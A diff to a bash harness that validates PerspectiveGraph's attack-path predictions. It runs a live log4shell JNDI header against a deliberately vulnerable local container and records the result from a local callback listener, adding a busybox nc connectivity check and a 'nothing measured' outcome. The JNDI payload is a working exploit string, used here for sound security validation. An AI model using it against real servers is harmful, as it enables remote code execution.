@@ -6,9 +6,13 @@
 # yourself: it brings up a genuinely-exploitable log4shell app, has PerspectiveGraph
 # surface the internet -> sensitive-asset path, then EXPLOITS the live app and takes
 # the verdict from an INDEPENDENT oracle - did the app actually make the JNDI
-# callback? A callback = confirmed; no callback (patched / blocked / not vulnerable)
-# = refuted. Either way the verdict is recorded with the path's server-captured
+# callback? A callback = confirmed; no callback (patched / not vulnerable) = refuted.
+# Either way the verdict is recorded with the path's server-captured
 # predicted score, so the calibration report grades a genuine outcome.
+#
+# Silence is an outcome only when a callback could have been heard: a connection made from
+# the target's own network has to arrive first, and the app has to answer the request that
+# carries the exploit. Otherwise the run stops with "nothing measured" and records nothing.
 #
 #   make validate-harness                    # default log4shell scenario
 #   TARGET_IMAGE=... EXPLOIT_HEADER=... make validate-harness   # point at another target
@@ -36,6 +40,9 @@ ORACLE_TIMEOUT=${ORACLE_TIMEOUT:-15}      # seconds to wait for the JNDI callbac
 # The header that triggers the vulnerable log4j lookup on the default app. The
 # ${jndi:...} must reach the app LITERALLY, so it is single-quoted here.
 EXPLOIT_HEADER=${EXPLOIT_HEADER:-'X-Api-Version: ${jndi:ldap://host.docker.internal:'"$CALLBACK_PORT"'/pg}'}
+# Makes the first connection, since the target's image may have no shell: the busybox that
+# docker-compose.yml already pins.
+BUSYBOX=busybox:1.37@sha256:9532d8c39891ca2ecde4d30d7710e01fb739c87a8b9299685c63704296b16028
 
 ROOT="$(cd "$(dirname "${BASH_SOURCE[0]}")/.." && pwd)"
 TMP="$(mktemp -d)"
@@ -49,7 +56,8 @@ die()  { printf '  \033[31mx\033[0m  %s\n' "$*" >&2; exit 1; }
 
 cleanup() {
   docker rm -f "$CONTAINER" >/dev/null 2>&1 || true
-  [ -n "${ORACLE_PID:-}" ] && kill "$ORACLE_PID" >/dev/null 2>&1 || true
+  # Waited for, or bash reports the kill after the script's last word.
+  [ -n "${ORACLE_PID:-}" ] && { kill "$ORACLE_PID"; wait "$ORACLE_PID"; } >/dev/null 2>&1 || true
   rm -rf "$TMP"
 }
 trap cleanup EXIT
@@ -105,38 +113,58 @@ PRED=$(echo "$MATCH" | sed -E 's/.*score=([0-9.]+).*/\1/')
 
 # ── 4. Exploit the LIVE app; take the verdict from the callback oracle ─
 say "4. exploit the live app - independent oracle: did it call back?"
-# One-shot TCP listener: exit 0 if it accepts a connection within the timeout, else 1.
-python3 - "$CALLBACK_PORT" "$ORACLE_TIMEOUT" >"$TMP/oracle.out" 2>&1 <<'PY' &
+# One-shot TCP listener on the callback port, in the background. Its last line says what it saw,
+# and it ends with 0 when a connection arrives within the timeout. Returns once it listens.
+listen() {
+  : >"$TMP/oracle.out" # what the last one said is not what this one says
+  python3 - "$CALLBACK_PORT" "$ORACLE_TIMEOUT" >"$TMP/oracle.out" 2>&1 <<'PY' &
 import socket, sys
 port, timeout = int(sys.argv[1]), int(sys.argv[2])
 s = socket.socket(); s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-s.bind(("0.0.0.0", port)); s.listen(1); s.settimeout(timeout)
+try:
+    s.bind(("0.0.0.0", port)); s.listen(1); s.settimeout(timeout)
+except OSError as e:
+    sys.exit("cannot listen on port %d: %s" % (port, e.strerror))
+print("listening", flush=True)
 try:
     c, a = s.accept(); print("callback from", a[0]); sys.exit(0)
 except socket.timeout:
     print("no callback within %ss" % timeout); sys.exit(1)
 PY
-ORACLE_PID=$!
-sleep 1  # let the listener bind
-warn "firing: curl http://localhost:${TARGET_PORT}/  -H '${EXPLOIT_HEADER%%:*}: \${jndi:ldap://host.docker.internal:${CALLBACK_PORT}/pg}'"
-curl -s -m 6 "http://localhost:${TARGET_PORT}/" -H "$EXPLOIT_HEADER" >/dev/null 2>&1 || true
+  ORACLE_PID=$!
+  until [ -s "$TMP/oracle.out" ] || ! kill -0 "$ORACLE_PID" 2>/dev/null; do sleep 0.1; done
+  grep -q '^listening' "$TMP/oracle.out" || die "nothing measured: $(tail -1 "$TMP/oracle.out")"
+}
+# heard waits for the listener, and says whether a connection arrived.
+heard() {
+  local arrived=0
+  wait "$ORACLE_PID" || arrived=$?
+  ORACLE_PID=""
+  ORACLE_MSG=$(tail -1 "$TMP/oracle.out")
+  return "$arrived"
+}
 
-if wait "$ORACLE_PID"; then OUTCOME=confirmed; else OUTCOME=refuted; fi
-ORACLE_PID=""
-ORACLE_MSG=$(cat "$TMP/oracle.out" 2>/dev/null || true)
-if [ "$OUTCOME" = confirmed ]; then ok "CONFIRMED - $ORACLE_MSG (the app is genuinely exploitable)"
-else warn "REFUTED - $ORACLE_MSG (no live exploitation: patched / blocked / not vulnerable)"; fi
+docker image inspect "$BUSYBOX" >/dev/null 2>&1 || docker pull -q "$BUSYBOX" >/dev/null \
+  || die "nothing measured: could not pull $BUSYBOX, which makes the first connection"
+listen
+SAID=$(docker run --rm --network "container:$CONTAINER" "$BUSYBOX" nc -w 5 host.docker.internal "$CALLBACK_PORT" 2>&1 </dev/null) || true
+heard || die "nothing measured: a connection from the target's network does not arrive on port $CALLBACK_PORT of this machine, so neither would a callback${SAID:+ ($SAID)}. Does a firewall here block it?"
+ok "a connection from the target's network arrives on port $CALLBACK_PORT"
+
+listen
+warn "firing: curl http://localhost:${TARGET_PORT}/  -H '${EXPLOIT_HEADER%%:*}: \${jndi:ldap://host.docker.internal:${CALLBACK_PORT}/pg}'"
+STATUS=$(curl -s -m 6 -o /dev/null -w '%{http_code}' "http://localhost:${TARGET_PORT}/" -H "$EXPLOIT_HEADER") || true
+
+if heard; then OUTCOME=confirmed; ok "CONFIRMED - $ORACLE_MSG (the app is genuinely exploitable)"
+elif [ "${STATUS:-000}" = 000 ]; then die "nothing measured: $ORACLE_MSG, but the app did not answer the request within 6s either - it stopped, or was too slow"
+else OUTCOME=refuted; ORACLE_MSG="$ORACLE_MSG, and the app answered HTTP $STATUS"
+  warn "REFUTED - $ORACLE_MSG (no live exploitation: patched / not vulnerable)"; fi
 
 # ── 5. Record the verdict with its server-captured predicted score ───
 say "5. record the real verdict -> calibration"
 BEFORE=$(curl -s "$API_URL/validations" | jq -c '.calibration | {samples,verdict}')
-cat > "$TMP/report.json" <<JSON
-{ "source": "validate-harness",
-  "findings": [
-    { "target": "$JEWEL", "from": "$ENTRY", "scope": "path", "outcome": "$OUTCOME",
-      "evidence": "live log4shell exploit attempt: ${ORACLE_MSG}" }
-  ] }
-JSON
+jq -n --arg id "${MATCH%% *}" --arg outcome "$OUTCOME" --arg evidence "live log4shell exploit attempt: $ORACLE_MSG" \
+  '{source: "validate-harness", findings: [{pathId: $id, scope: "path", outcome: $outcome, evidence: $evidence}]}' >"$TMP/report.json"
 "$TMP/pg" importverdicts --file "$TMP/report.json" --api "$API_URL"
 
 # ── 6. Show the calibration delta ────────────────────────────────────
